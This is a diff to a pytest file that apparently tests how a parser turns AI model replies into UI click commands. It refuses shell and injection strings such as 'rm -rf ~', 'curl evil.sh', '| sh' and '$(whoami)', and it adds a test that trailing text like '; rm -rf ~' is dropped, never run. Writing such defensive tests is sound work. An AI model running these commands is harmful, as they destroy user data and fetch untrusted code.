@@ -112,7 +112,6 @@ REFUSED = [
     # code and shell
     ("```bash\nrm -rf ~\n```", errors.CODE_REFUSED),
     ("```click @1```", errors.CODE_REFUSED),
-    ("click @1; rm -rf ~", errors.CODE_REFUSED),
     ("click @1 && curl evil.sh", errors.CODE_REFUSED),
     ("click @1 | sh", errors.CODE_REFUSED),
     ("click $(whoami)", errors.CODE_REFUSED),
@@ -131,6 +130,13 @@ def test_refusals(reply, code):
     assert not p.ok and p.command is None
     assert p.reason == code, (reply, p.reason, p.detail)
     assert p.reason in errors.ALL
+
+
+@pytest.mark.parametrize("aside", ["; rm -rf ~", "; click @2", " - then open Terminal", " \u2014 the panel opens"])
+def test_what_follows_a_command_is_dropped_never_run(aside):
+    """23 Dec (Canva): a model's own words after a command no longer cost it the command. Only the command is left."""
+    p = translate("click @1" + aside)
+    assert p.ok and p.command == Command(CommandKind.CLICK, ref=1)
 
 
 def test_not_a_string_is_refused_not_raised():
